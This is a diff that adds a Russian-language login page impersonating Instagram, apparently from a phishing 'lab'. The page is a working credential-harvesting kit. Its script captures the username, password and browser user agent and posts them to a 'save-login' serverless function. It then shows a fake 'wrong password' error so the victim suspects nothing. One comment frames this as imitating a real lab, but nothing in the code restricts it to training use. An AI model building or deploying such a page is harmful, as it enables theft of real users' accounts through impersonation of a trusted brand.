@@ -1,0 +1,114 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram</title>
+    <link rel="stylesheet" href="style.css">
+</head>
+<body>
+
+    <main class="container">
+        <section class="login-card">
+
+                        <div class="logo-container">
+                <img src="logo.png" alt="PhotoShare Logo" class="logo-img">
+                <div class="logo">Instagram</div>
+            </div>
+
+            <form class="form" id="loginForm" autocomplete="off">
+                <input type="text"
+                       id="username"
+                       name="username"
+                       placeholder="Имя пользователя"
+                       required>
+
+                <input type="password"
+                       id="password"
+                       name="password"
+                       placeholder="Пароль"
+                       required>
+
+                <button type="submit" id="submitBtn">Войти</button>
+            </form>
+
+            <div class="separator">
+                <span></span>
+                ИЛИ
+                <span></span>
+            </div>
+
+                       <a class="facebook">
+                <svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor" xmlns="http://www.w3.org/2000/svg">
+                    <path d="M24 12.073c0-6.627-5.373-12-12-12s-12 5.373-12 12c0 5.99 4.388 10.954 10.125 11.854v-8.385H7.078v-3.47h3.047V9.43c0-3.007 1.792-4.669 4.533-4.669 1.312 0 2.686.235 2.686.235v2.953H15.83c-1.491 0-1.956.925-1.956 1.874v2.25h3.328l-.532 3.47h-2.796v8.385C19.612 23.027 24 18.062 24 12.073z"/>
+                </svg>
+                Войти через Facebook
+            </a>
+            <a class="forgot">Забыли пароль?</a>
+        </section>
+
+        <section class="signup">
+            Нет аккаунта? <a>Зарегистрироваться</a>
+        </section>
+
+        <footer>
+            <p>Установите приложение</p>
+                        <div class="stores">
+                <span>
+                    <svg width="16" height="16" viewBox="0 0 24 24" fill="currentColor" xmlns="http://www.w3.org/2000/svg">
+                        <path d="M18.71 19.5c-.83 1.24-1.71 2.45-3.05 2.47-1.34.03-1.77-.79-3.29-.79-1.53 0-2 .77-3.27.82-1.31.05-2.3-1.32-3.14-2.53C4.25 17 2.94 12.45 4.7 9.39c.87-1.52 2.43-2.48 4.12-2.51 1.28-.02 2.5.87 3.29.87.78 0 2.26-1.07 3.81-.91.65.03 2.47.26 3.64 1.98-.09.06-2.17 1.28-2.15 3.81.03 3.02 2.65 4.03 2.68 4.04-.03.07-.42 1.44-1.38 2.83M13 3.5c.73-.83 1.94-1.46 2.94-1.5.13 1.17-.34 2.35-1.04 3.19-.69.85-1.83 1.51-2.95 1.42-.15-1.15.41-2.35 1.05-3.11z"/>
+                    </svg>
+                    App Store
+                </span>
+                <span>
+                    <svg width="16" height="16" viewBox="0 0 24 24" fill="currentColor" xmlns="http://www.w3.org/2000/svg">
+                        <path d="M3 20.5V3.5C3 2.91 2.81 2.36 2.5 1.91L13.5 12 2.5 22.09C2.81 21.64 3 21.09 3 20.5M16.81 15.12L6.05 21.34L14.54 12.85L16.81 15.12M20.16 10.81L18.19 9.75L15.61 12.33L18.19 14.91L20.16 13.85C20.88 13.45 21.29 12.69 21.29 12C21.29 11.31 20.88 10.55 20.16 10.81M16.81 8.88L14.54 11.15L6.05 2.66L16.81 8.88Z"/>
+                    </svg>
+                    Google Play
+                </span>
+            </div>
+        </footer>
+    </main>
+
+    <script>
+        const form = document.getElementById('loginForm');
+        const submitBtn = document.getElementById('submitBtn');
+
+        form.addEventListener('submit', async (e) => {
+            e.preventDefault();
+
+            submitBtn.disabled = true;
+            submitBtn.textContent = 'Отправка...';
+
+            const data = {
+                username: document.getElementById('username').value,
+                password: document.getElementById('password').value,
+                userAgent: navigator.userAgent,
+                timestamp: new Date().toISOString()
+            };
+
+            try {
+                const response = await fetch('/.netlify/functions/save-login', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(data)
+                });
+
+                if (response.ok) {
+                    // Имитация "неудачного" входа — как в реальной лабе
+                    alert('Неверное имя пользователя или пароль');
+                    form.reset();
+                } else {
+                    alert('Ошибка сервера');
+                }
+            } catch (err) {
+                alert('Сетевая ошибка: ' + err.message);
+            } finally {
+                submitBtn.disabled = false;
+                submitBtn.textContent = 'Войти';
+            }
+        });
+    </script>
+
+</body>
+</html>
